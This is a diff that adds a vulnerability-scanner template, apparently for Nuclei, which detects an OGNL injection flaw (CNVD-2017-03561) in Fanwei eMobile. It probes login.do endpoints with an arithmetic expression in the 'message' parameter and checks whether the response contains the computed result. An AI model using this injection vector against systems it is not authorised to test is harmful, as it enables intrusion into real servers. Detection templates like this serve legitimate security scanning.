@@ -1,0 +1,26 @@
+id: CNVD-2017-03561
+info:
+  name: Fanwei eMobile - OGNL Injection
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2017
+  - emobile
+  - ognl
+  - fanwei
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/login.do?message={{num1}}*{{num2}}'
+  - '{{BaseURL}}/login/login.do?message={{num1}}*{{num2}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{result}}'
+  - type: status
+    status:
+    - 200
